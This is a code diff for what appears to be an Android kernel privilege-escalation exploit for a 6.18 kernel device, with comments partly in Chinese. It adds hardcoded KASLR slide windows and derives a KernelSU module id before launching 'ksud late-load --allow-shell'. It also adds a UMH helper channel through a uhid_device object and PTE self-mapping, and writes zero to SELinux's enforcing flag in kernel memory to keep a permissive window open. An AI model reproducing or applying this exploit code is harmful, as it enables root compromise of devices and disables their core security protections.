@@ -49,6 +49,11 @@
 #define KG_LINK_BPF_CAPSET  0xffffffc0806993b0ULL
 /* selinux_state 内核镜像数据 link = 0xffffffc080000000 + (pa_base+0x299a000 对应镜像偏移 0x299a630) */
 #define KG_LINK_SELINUX_ST  0xffffffc08299a630ULL
+/* 6.18.21 PYB110 KASLR slide window (from 143204-profile-g5489049a8442.json,
+ * validated on this device): slide in [slide_min, slide_max), 2 MiB aligned. */
+#define KG_SLIDE_MIN    0xf8fe00000ULL
+#define KG_SLIDE_MAX    0x2eafa00000ULL
+#define KG_SLIDE_ALIGN  0x200000ULL
 #include "ksu_syms_link.inc"
 
 static inline void kg_dsb_ish(void) { __asm__ __volatile__("dsb ish" ::: "memory"); }
@@ -212,10 +217,16 @@ static int kg_scan_app_libksud(char *exe, size_t execap, char *pkg, size_t pkgca
         while ((de2 = readdir(d2)) != NULL) {
             if (de2->d_name[0] == '.') continue;
             char cand[768];
-            snprintf(cand, sizeof(cand), "%s/%s/lib/arm64/libksud.so", lvl1, de2->d_name);
-            if (access(cand, X_OK) != 0)
-                snprintf(cand, sizeof(cand), "%s/%s/lib/arm64-v8a/libksud.so", lvl1, de2->d_name);
-            if (access(cand, X_OK) == 0) {
+            int hit = 0;
+            for (int a = 0; a < 2 && !hit; a++) {
+                snprintf(cand, sizeof(cand), "%s/%s/lib/%s/libksud.so",
+                         lvl1, de2->d_name, a == 0 ? "arm64" : "arm64-v8a");
+                struct stat sst;
+                if (access(cand, X_OK) == 0 && stat(cand, &sst) == 0 &&
+                    sst.st_size > (1 << 20))
+                    hit = 1;
+            }
+            if (hit) {
                 if (exe && execap) snprintf(exe, execap, "%s", cand);
                 if (pkg && pkgcap) {
                     char nm[256];
@@ -242,6 +253,35 @@ static int kg_wait_module_live(const char *name, int polls) {
     return -1;
 }
 
+/* Derive the KernelSU KMI id from osrelease, e.g.
+ * "6.18.21-android17-5-g5489049a8442-ab16881216-4k" -> "android17-6.18-kg5".
+ * FinaSU splits its 6.18 modules by kg generation {5,6}; pick the largest
+ * generation <= current (latest when the release has no generation), as
+ * done by the 143204 umh-61821 helper. Fallback: android17-6.18-kg5. */
+static void kg_derive_kmi(const char *rel, char *out, size_t cap) {
+    int maj = 0, min = 0, android = 0, gen = -1;
+    const char *p = strstr(rel, "-android");
+    if (sscanf(rel, "%d.%d", &maj, &min) == 2 && p != NULL) {
+        if (sscanf(p, "-android%d-%d-", &android, &gen) != 2) {
+            if (sscanf(p, "-android%d-", &android) != 1) android = 0;
+            gen = -1;
+        }
+        if (android > 0) {
+            int kg;
+            if (android == 17 && maj == 6 && min == 18) {
+                if (gen < 0) kg = 6;
+                else if (gen >= 6) kg = 6;
+                else kg = 5;
+            } else {
+                kg = (gen < 0 || gen < 5) ? 5 : (gen > 6 ? 6 : gen);
+            }
+            snprintf(out, cap, "android%d-%d.%d-kg%d", android, maj, min, kg);
+            return;
+        }
+    }
+    snprintf(out, cap, "%s", "android17-6.18-kg5");
+}
+
 /* Channel A: let ksud handle the late-load (/data/adb/ksud if present, else
  * the manager's libksud.so). ksud reads /proc/kallsyms (kptr_restrict=1,
  * CAP_SYSLOG via the patched LSM capable static calls), resolves and loads its
@@ -259,16 +299,31 @@ static int kg_ksud_late_load(void) {
         logmsg("KSUGATE ksud not found (/data/adb/ksud or /data/app/*/*/lib/arm64/libksud.so)");
         return -1;
     }
-    logmsg("KSUGATE ksud late-load: exe=%s pkg=%s", exe, pkg[0] ? pkg : "(default)");
+    char kmi[64];
+    {
+        char *rb = NULL; size_t rn = 0;
+        char rel[128] = "";
+        if (kg_read_file("/proc/sys/kernel/osrelease", &rb, &rn) == 0) {
+            size_t l = 0;
+            while (l < rn && l + 1 < sizeof(rel) && rb[l] != '\n' && rb[l] != '\r') {
+                rel[l] = rb[l]; l++;
+            }
+            rel[l] = 0;
+            free(rb);
+        }
+        kg_derive_kmi(rel, kmi, sizeof(kmi));
+        logmsg("KSUGATE kmi derived=%s (osrelease=%s)", kmi, rel);
+    }
+    logmsg("KSUGATE ksud late-load: exe=%s pkg=%s kmi=%s", exe, pkg[0] ? pkg : "(default)", kmi);
     pid_t pid = fork();
     if (pid == 0) {
         int lf = open("/dev/null", O_WRONLY);
         if (lf >= 0) { dup2(lf, 1); dup2(lf, 2); close(lf); }
         if (pkg[0])
-            execl(exe, "ksud", "late-load", "--allow-shell", "--kmi", "android17-6.18-kg5",
+            execl(exe, "ksud", "late-load", "--allow-shell", "--kmi", kmi,
                   "--package-name", pkg, (char *)NULL);
         else
-            execl(exe, "ksud", "late-load", "--allow-shell", "--kmi", "android17-6.18-kg5",
+            execl(exe, "ksud", "late-load", "--allow-shell", "--kmi", kmi,
                   (char *)NULL);
         _exit(127);
     }
@@ -355,6 +410,14 @@ static int ksu_gate_tests(uint64_t slide, const char *tag, volatile uint8_t *enf
            tag ? tag : "?", (int)getuid(), (int)geteuid(), enforce,
            (unsigned long long)slide, dir);
     kg_check(enforce == 0, "gate_enforcing_0");
+    {
+        int sok = (slide >= KG_SLIDE_MIN && slide < KG_SLIDE_MAX &&
+                   (slide & (KG_SLIDE_ALIGN - 1ULL)) == 0);
+        logmsg("KSUGATE slide bounds/align: slide=0x%llx [0x%llx,0x%llx) align=0x%llx ok=%d",
+               (unsigned long long)slide, (unsigned long long)KG_SLIDE_MIN,
+               (unsigned long long)KG_SLIDE_MAX, (unsigned long long)KG_SLIDE_ALIGN, sok);
+        kg_check(sok, "slide_bounds_align");
+    }
 
     int kg_fast = (getenv("KSU_GATE_FULL") == NULL);
     if (kg_fast) {
@@ -557,6 +620,11 @@ static int ksu_gate_tests(uint64_t slide, const char *tag, volatile uint8_t *enf
             free(rb);
         }
         logmsg("KSUGATE osrelease=%s", rel);
+        {
+            char kmi_dbg[64];
+            kg_derive_kmi(rel, kmi_dbg, sizeof(kmi_dbg));
+            logmsg("KSUGATE kmi derived=%s (from osrelease)", kmi_dbg);
+        }
     }
     char slide_str[32];
     snprintf(slide_str, sizeof(slide_str), "0x%llx", (unsigned long long)slide);
@@ -744,6 +812,9 @@ static int ksu_gate_tests(uint64_t slide, const char *tag, volatile uint8_t *enf
  * 校验槽位后开 G1 门，执行 ksu_gate_tests，再恢复 keys/enforcing。
  * pte 为 PTE 页自映射视图；k_idx/s_idx 必须是此前未访问过的 PTE 下标
  * （避免陈旧 TLB）。返回失败计数（0=全部通过）。 */
+#ifdef KSU_UMH_INC
+static uint64_t kg_umh_obj = 0;   /* uhid_device object (direct map), set by caller */
+#endif
 #ifndef KG_OFF_PA_K
 #define KG_OFF_PA_K 0x2991000ULL
 #endif
@@ -883,6 +954,34 @@ static int ksu_gate_selfmap_run(volatile uint64_t *pte, uint8_t *region,
         kg_check(getuid() == 0 && geteuid() == 0, "uid_is_0");
         if (getuid() != 0 || geteuid() != 0) fails++;
     }
+#ifdef KSU_UMH_INC
+    /* 可选 UMH 通道：kernelsu 未 Live 时用内核域 UMH helper（libksud late-load）
+     * 代替 shell 域 ksud，无需依赖 capset/static_call 旁路即可加载。
+     * 调用方在调用前设置 kg_umh_obj = uhid_device 对象地址并设置 KSU_GATE_UMH=1。 */
+    if (getenv("KSU_GATE_UMH") && kg_umh_obj) {
+        char ml[256] = {0};
+        int st = kg_module_state("kernelsu", ml, sizeof(ml));
+        if (st != 1) {
+            const char *uh = getenv("KSU_UMH_HELPER");
+            const char *um = getenv("KSU_UMH_MARKER");
+            if (!uh || !*uh) uh = "/data/local/tmp/umh_ksu_helper";
+            if (!um || !*um) um = "/data/local/tmp/ksu_load_marker.txt";
+            int ur = ksu_umh_trigger(pte, region, kg_umh_obj, slide, pte_flags,
+                                     uh, um, "KSU_HELPER_DONE", 25000, "GATE");
+            int wi = kg_wait_module_live("kernelsu", 200);
+            logmsg("KSUGATE UMH channel: trigger=%d live_poll=%d", ur, wi);
+            kg_check(ur == 0 && wi >= 0, "umh_ksud_late_load_live");
+            /* helper 退出前把 enforcing 恢复为 1：重新打开 permissive 窗口 */
+            *(volatile uint8_t *)(s + KG_OFF_ENFORCING) = 0;
+            kg_dsb_ish();
+            long rb = -1;
+            kg_read_int_file("/sys/fs/selinux/enforce", &rb);
+            logmsg("KSUGATE UMH channel: re-assert enforcing=0 (readback=%ld)", rb);
+        } else {
+            logmsg("KSUGATE UMH channel: kernelsu already live [%s] (skip)", ml);
+        }
+    }
+#endif
     fails += ksu_gate_tests(slide, tag, s + KG_OFF_ENFORCING);
     /* 恢复 keys */
     *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_0) = o_c0;
